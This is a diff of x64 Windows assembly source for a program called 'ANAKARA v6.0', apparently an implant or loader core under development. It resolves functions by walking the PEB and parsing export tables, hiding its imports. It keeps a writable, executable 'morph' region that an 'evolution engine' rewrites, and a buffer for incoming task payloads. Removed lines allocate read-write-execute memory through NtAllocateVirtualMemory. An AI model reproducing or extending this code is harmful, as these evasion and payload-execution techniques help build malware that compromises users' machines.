@@ -1,4 +1,4 @@
-; ANAKARA v6.0 Unified Native Binary - Single File
+; ANAKARA v6.0 Unified Native Binary v2 - FIXED
 ; nasm -f win64 anakara_unified.asm -o anakara_core.obj
 ; GoLink.exe /entry anakara_main /console /o anakara_core.exe anakara_core.obj
 
@@ -21,7 +21,6 @@ section .rdata readonly align=16
     s_banner:   db 'ANAKARA v6.0 Native Core OK',13,10,0
     s_hb:       db 'ANAKARA v6.0 Heartbeat',13,10,0
     s_notask:   db 'ANAKARA v6.0 Idle',13,10,0
-    s_ntdll:    db 'ntdll.dll',0
     s_AllocVM:  db 'NtAllocateVirtualMemory',0
     s_QryTime:  db 'NtQuerySystemTime',0
 
@@ -112,9 +111,7 @@ section .data readwrite align=16
 section .bss align=16
     tsk_buf:    resb MAX_PAYLOAD + HEADER_SIZE + INTEGRITY_SIZE
     hsh_buf:    resb 32
-
-section .morph progbits alloc exec write align=4096
-    resb MORPH_SZ
+    morph_mem:  resb MORPH_SZ
 
 section .text code align=16
 
@@ -131,7 +128,9 @@ anakara_main:
     call Resolv
     test eax, eax
     jnz .die
-    call InitM
+    ; Morph region is now in .bss (no runtime alloc needed for bootstrap)
+    lea rax, [morph_mem]
+    mov [morph_ptr], rax
 .lp:
     inc dword [cyc_cnt]
     call ChkHB
@@ -149,7 +148,11 @@ anakara_main:
     pop rbx
     ret
 
+; === PEB WALK SYSCALL RESOLUTION ===
 Resolv:
+    push rbx
+    push rsi
+    push rdi
     mov rax, gs:[0x60]
     mov rax, [rax+0x18]
     mov rsi, [rax+0x20]
@@ -177,11 +180,19 @@ Resolv:
     call RExp
     mov [pQryTime], rax
     xor eax, eax
+    pop rdi
+    pop rsi
+    pop rbx
     ret
 .rf:
     mov eax, 1
+    pop rdi
+    pop rsi
+    pop rbx
     ret
 
+; === EXPORT TABLE RESOLVER ===
+; RCX=func_name(ASCII), RDX=module_base -> RAX=address
 RExp:
     push rbx
     push rsi
@@ -241,25 +252,7 @@ RExp:
     pop rbx
     ret
 
-InitM:
-    mov rcx, 0
-    lea rdx, [morph_ptr]
-    mov r8, 0
-    mov r9, MORPH_SZ
-    mov qword [rsp+32], 0x1000
-    mov qword [rsp+40], 0x40
-    mov rax, [pAllocVM]
-    test rax, rax
-    jz .imf
-    call rax
-    test eax, eax
-    jnz .imf
-    xor eax, eax
-    ret
-.imf:
-    mov eax, 1
-    ret
-
+; === HEARTBEAT CHECK ===
 ChkHB:
     mov rax, [pQryTime]
     test rax, rax
@@ -280,6 +273,7 @@ ChkHB:
 .hs:
     ret
 
+; === EVOLUTION ENGINE ===
 EvoRun:
     push rbx
     push rsi
@@ -333,9 +327,10 @@ EvoRun:
     xor eax, eax
     ret
 
+; === STUBS (expandable) ===
 Prn:
     ret
 Slp:
     ret
 
-; END ANAKARA v6.0 UNIFIED
+; END ANAKARA v6.0 UNIFIED v2
